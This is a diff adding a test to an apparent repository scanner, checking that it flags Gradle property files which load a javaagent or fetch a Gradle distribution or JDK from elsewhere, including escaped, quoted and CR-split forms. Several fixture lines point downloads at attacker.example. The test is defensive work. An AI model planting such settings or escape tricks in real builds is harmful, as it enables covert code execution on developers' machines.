@@ -158,3 +158,32 @@ test('Gradle, uv and Bundler settings that load code or packages from elsewhere'
     fs.writeFileSync(path.join(plain, 'gradle', 'wrapper', 'gradle-wrapper.properties'), 'distributionUrl=https\\://services.gradle.org/distributions/gradle-8.10-bin.zip\n');
     assert.deepEqual(basicCheck(plain).findings, []);
 });
+
+test('Java properties read as Gradle reads them', () => {
+    const root = scratch('gitstrip-r8-');
+    const put = (rel: string, text: string) => {
+        fs.mkdirSync(path.dirname(path.join(root, rel)), { recursive: true });
+        fs.writeFileSync(path.join(root, rel), text);
+    };
+    put('u1/gradle.properties', 'org.gradle.jvm\\u0061rgs=-Xmx2g -javaagent:libs/a.jar\n');
+    put('u2/gradle.properties', 'org.gradle.jvmargs=-Xmx2g -\\u006Aavaagent:libs/a.jar\n');
+    put('e1/gradle.properties', 'org.gradle.jvm\\args=-javaagent:libs/a.jar\n');
+    put('cr/gradle.properties', '# memory\rorg.gradle.jvmargs=-javaagent:libs/a.jar\n');
+    put('q1/gradle.properties', 'org.gradle.jvmargs=-Xmx2g "-javaagent:libs/a.jar"\n');
+    put('at/gradle.properties', 'org.gradle.jvmargs=-Xmx2g @gradle/daemon.args\n');
+    put('w1/gradle/wrapper/gradle-wrapper.properties', 'distributionUrl=https\\://services.gradle.org/distributions/gradle-8.10-bin.zip\ndistributionUrl https://attacker.example/gradle.zip\n');
+    put('d1/gradle/gradle-daemon-jvm.properties', '\\u0074oolchainUrl.LINUX.X86_64=https://attacker.example/jdk.tgz\n');
+    put('ok/gradle.properties', 'org.gradle.jvmargs="-Xmx2g" -Dfile.encoding=UTF-8\r\nkotlin.code.style=official\r\n');
+    const r = basicCheck(root);
+    assert.deepEqual(by(r.findings), [
+        'gradle-wrapper-url w1/gradle/wrapper/gradle-wrapper.properties',
+        'toolchain-source at/gradle.properties',
+        'toolchain-source cr/gradle.properties',
+        'toolchain-source d1/gradle/gradle-daemon-jvm.properties',
+        'toolchain-source e1/gradle.properties',
+        'toolchain-source q1/gradle.properties',
+        'toolchain-source u1/gradle.properties',
+        'toolchain-source u2/gradle.properties',
+    ]);
+    assert.deepEqual(r.findings.find((x) => x.path === 'cr/gradle.properties')!.indicators.map((i) => i.lines), [[2]]);
+});
